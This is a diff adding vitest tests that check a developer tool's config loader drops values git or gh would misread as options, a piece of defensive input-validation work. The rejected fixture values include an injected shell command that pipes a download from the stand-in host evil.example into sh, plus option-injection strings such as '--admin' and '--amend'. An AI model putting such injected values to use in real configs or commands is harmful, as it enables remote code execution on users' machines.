@@ -1,5 +1,8 @@
-import { describe, it, expect } from "vitest";
-import { validateConfig, SCRUM_PRESET, KANBAN_PRESET, SIMPLE_PRESET, PRESETS } from "../src/config.js";
+import { describe, it, expect, beforeEach, afterEach } from "vitest";
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from "fs";
+import { join } from "path";
+import { tmpdir } from "os";
+import { validateConfig, loadConfig, SCRUM_PRESET, KANBAN_PRESET, SIMPLE_PRESET, PRESETS } from "../src/config.js";
 
 describe("validateConfig", () => {
   it("returns no warnings for valid config", () => {
@@ -240,5 +243,50 @@ describe("presets", () => {
     expect(PRESETS.kanban).toBe(KANBAN_PRESET);
     expect(PRESETS.simple).toBe(SIMPLE_PRESET);
     expect(PRESETS.custom).toBeDefined();
+  });
+});
+
+describe("loadConfig drops config values git or gh would misread as options or lists", () => {
+  let dir: string;
+  const load = (raw: Record<string, unknown>) => {
+    writeFileSync(join(dir, ".devflow", "config.json"), JSON.stringify(raw));
+    return loadConfig(dir);
+  };
+
+  beforeEach(() => {
+    dir = mkdtempSync(join(tmpdir(), "devflow-config-"));
+    mkdirSync(join(dir, ".devflow"));
+  });
+  afterEach(() => rmSync(dir, { recursive: true, force: true }));
+
+  it("keeps names with emoji, spaces and & and drops a leading dash, commas and control characters", () => {
+    const config = load({
+      prReviewers: ["octocat", "jane_acme", "my-org/core-team", "x;curl${IFS}evil.example|sh", "--admin", 42],
+      scopes: [
+        { value: "auth", description: "ok" },
+        { value: "R&D ✨", description: "ok" },
+        { value: "a,b", description: "bad" },
+      ],
+      branchTypes: ["feat", "🐛 bug", "-x", "", "a\nb", 7],
+      commitTypes: [{ value: "fix", label: "fix" }, { value: "--amend", label: "bad" }],
+      issueTypes: [
+        { ...SCRUM_PRESET.issueTypes[0], labelColor: "good first issue 👍" },
+        { ...SCRUM_PRESET.issueTypes[1], labelColor: "bug,wontfix" },
+        { ...SCRUM_PRESET.issueTypes[2], labelColor: undefined },
+        { ...SCRUM_PRESET.issueTypes[3], labelColor: "--repo=o/r" },
+      ],
+    });
+
+    expect(config.prReviewers).toEqual(["octocat", "jane_acme", "my-org/core-team"]);
+    expect(config.scopes.map((s) => s.value)).toEqual(["auth", "R&D ✨"]);
+    expect(config.branchTypes).toEqual(["feat", "🐛 bug"]);
+    expect(config.commitTypes.map((t) => t.value)).toEqual(["fix"]);
+    expect(config.issueTypes.map((t) => t.labelColor)).toEqual(["good first issue 👍", undefined]);
+  });
+
+  it.each(["scrum", "kanban", "simple"] as const)("keeps every built-in value of the %s preset", (preset) => {
+    const config = load({ preset });
+    expect(config.issueTypes).toEqual(PRESETS[preset].issueTypes);
+    expect(config.branchTypes).toEqual(loadConfig(tmpdir()).branchTypes);
   });
 });
